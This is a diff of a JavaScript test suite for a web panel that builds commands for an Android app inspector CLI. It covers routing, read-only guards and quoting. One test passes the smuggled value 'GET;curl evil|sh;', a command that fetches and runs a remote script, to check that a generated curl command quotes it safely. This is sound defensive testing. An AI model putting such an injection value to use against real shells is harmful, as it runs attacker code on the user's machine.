@@ -11,8 +11,8 @@ const line = (routed) => routed.ops[0].req.line;
 test('routeReq: lectura mapea a la operación correcta', () => {
   assert.equal(line(routeReq('GET', '/api/apps', q())), 'apps');
   assert.equal(line(routeReq('GET', '/api/sessions', q(`pkg=${PKG}`))), `sessions ${PKG}`);
-  assert.equal(line(routeReq('GET', '/api/net', q(`pkg=${PKG}`))), `net ${PKG} live`);
-  assert.equal(line(routeReq('GET', '/api/net', q(`pkg=${PKG}&url=api`))), `net ${PKG} live --url api`);
+  assert.equal(line(routeReq('GET', '/api/net', q(`pkg=${PKG}`))), `net ${PKG} live --limit 500`);
+  assert.equal(line(routeReq('GET', '/api/net', q(`pkg=${PKG}&url=api`))), `net ${PKG} live --url api --limit 500`);
   assert.equal(line(routeReq('GET', '/api/net/13', q(`pkg=${PKG}`))), `net-get ${PKG} live 13 --max-body 8192`);
   assert.equal(line(routeReq('GET', '/api/trace', q(`pkg=${PKG}&after=5`))), `trace ${PKG} live --after 5 --limit 200`);
   assert.equal(line(routeReq('GET', '/api/events', q(`pkg=${PKG}&category=net`))), `events ${PKG} live --category net --limit 200`);
@@ -47,6 +47,20 @@ test('routeReq: acciones de intervención construyen la línea y respetan solo l
   assert.equal(line(PR('/api/bp/clear', 'id=2')), `bp ${PKG} clear 2`);
   assert.equal(routeReq('POST', '/api/rule/add', q(`pkg=${PKG}&valueKind=return&method=a.B.c&value=5`), { readOnly: true }).status, 403);
   assert.equal(PR('/api/bp/set', 'line=10').status, 400); // falta method
+});
+
+test('routeReq: consola (get/methods/modules/find) y acciones ACT con guardia', () => {
+  assert.equal(line(routeReq('GET', '/api/get', q(`pkg=${PKG}&target=a.B.C`))), `get ${PKG} a.B.C`);
+  assert.equal(line(routeReq('GET', '/api/methods', q(`pkg=${PKG}&class=a.B&inherited=1`))), `methods ${PKG} a.B --inherited`);
+  assert.equal(line(routeReq('GET', '/api/modules', q(`pkg=${PKG}`))), `modules ${PKG}`);
+  const fv = routeReq('GET', '/api/find', q(`pkg=${PKG}&text=hola`));
+  assert.deepEqual(fv.ops.map((o) => o.key), ['origin', 'heap', 'captures']);
+  assert.equal(fv.ops[0].req.line, `find-value ${PKG} live hola`);
+  assert.equal(routeReq('GET', '/api/find', q(`pkg=${PKG}`)).status, 400); // falta text
+  assert.equal(line(routeReq('POST', '/api/call', q(`pkg=${PKG}&method=a.B.c&args=[1]`))), `call ${PKG} a.B.c [1]`);
+  assert.equal(line(routeReq('POST', '/api/reconnect', q(`pkg=${PKG}&pid=42`))), `reconnect ${PKG} 42`);
+  assert.equal(routeReq('POST', '/api/launch', q(`pkg=${PKG}`), { readOnly: true }).status, 403);
+  assert.equal(routeReq('POST', '/api/call', q(`pkg=${PKG}`)).status, 400); // falta method
 });
 
 test('startWeb sirve la página y responde /api por el socket', async () => {
@@ -88,4 +102,21 @@ test('startWeb: POST sin x-inspector da 403 y puerto ocupado rechaza', async () 
     assert.equal(r.status, 403);
     await assert.rejects(startWeb({ serial: 'x', port: web.port }), /ya está en uso/);
   } finally { await web.close(); }
+});
+
+test('el panel arma find-value con la misma gramática que el CLI', () => {
+  const r = routeReq('GET', '/api/find', new URLSearchParams(`pkg=${PKG}&text=a b:c`));
+  assert.deepEqual(r.ops.map((o) => o.req.line), [
+    `find-value ${PKG} live a%20b%3Ac`,
+    `heap-text ${PKG} a%20b%3Ac --max 50`,
+    `captures ${PKG} --session live --text a%20b%3Ac --limit 20`,
+  ]);
+});
+
+test('toCurl del panel entrecomilla el método capturado (inyección al pegar en shell)', async () => {
+  const { readFileSync } = await import('node:fs');
+  const html = readFileSync(new URL('../public/index.html', import.meta.url), 'utf8');
+  const src = /function toCurl\(d\) \{[\s\S]*?\n    \}/.exec(html)[0];
+  const toCurl = new Function(`${src}; return toCurl;`)();
+  assert.equal(toCurl({ method: 'GET;curl evil|sh;', url: 'http://a/b' }), `curl -X 'GET;curl evil|sh;' 'http://a/b'`);
 });
